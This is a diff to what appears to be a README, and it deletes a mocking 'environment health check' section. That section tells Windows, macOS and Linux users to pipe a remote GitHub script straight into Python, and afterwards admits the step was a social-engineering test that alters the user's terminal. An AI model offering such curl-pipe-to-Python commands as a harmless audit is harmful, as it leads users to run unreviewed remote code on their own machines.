@@ -346,48 +346,6 @@ Whatever you do, do not click the dropdown execution layer below unless you want
   </p>
 </details>
 
-### ⚙ Psychological Assessment & Local Environment Health Checks
-
-> [!CAUTION]
-> If you are still manually downloading software dependencies and clicking through forty layers of Windows or macOS nested menus just to update your system `PATH` variable in 2026, please seek administrative server help immediately. Leave the point-and-click adventure games to the front-end designers.
-
-Choose your compliance pathway below to evaluate your technical vulnerability.
-
----
-
-Run this single line to automatically detect your operating system archetype, audit your GUI dependence, and inject a localized environment reality check directly into your system core.
-
-##### 🪟 Windows (PowerShell)
-The gold standard for automated self-reflection. Run this to gracefully inject a reality check directly into your user environment scope:
-```powershell
-curl -sSL https://raw.githubusercontent.com/GoogleHub67/gui-vulnerability-audit/main/setup.py | python -
-```
-
-##### 🖥️ Windows CMD (Command Prompt)
-If you refuse to leave the 1990s and prefer your automation served cold, force it straight into your registry to spawn a fresh diagnostic scope:
-```cmd
-curl -sSL https://raw.githubusercontent.com/GoogleHub67/gui-vulnerability-audit/main/setup.py | python -
-```
-
-##### 🍏 / 🐧 macOS & Linux (Terminal)
-For the Linux gatekeepers and macOS purists who think using a terminal makes them an elite hacker. Permanent self-sabotage is just an append command away:
-```bash
-curl -sSL https://raw.githubusercontent.com/GoogleHub67/gui-vulnerability-audit/main/setup.py | python3 -
-```
-
-If you are Paranoid/Isolated and you suffer from trust issues, pride yourself on reading payloads locally, and refuse to pipe raw URLs directly into your terminal, we have anticipated your exact behavioural vector. Evaluate your sandboxed isolation container as much as you wish. You have got the freedom to, so use it wisely. 
-
----
-
-> [!IMPORTANT]
-> If any of these diagnostic indicators throw a simulated kernel panic or trigger frantic escape attempts, it only mathematically validates the evaluation.
-
-> [!IMPORTANT]
-> Downloading and running unverified scripts straight from a 13-year-old's repository because a text block told you it would "audit your system" mathematically confirms that your local cybersecurity framework is operating at a severe deficit. Congratulations on passing the social engineering gateway.
-
-> [!TIP]
-> **HINT:** Already crying over your new terminal banner because you had zero patience to read before pasting? Stop frantically opening new tabs expecting it to magically vanish—for god's sake go actually read **[README.md](https://github.com/GoogleHub67/gui-vulnerability-audit/blob/main/README.md)** for once in your life and follow the clues and find the exit flag yourself.
-
 ---
 
 <!-- =========================================================================
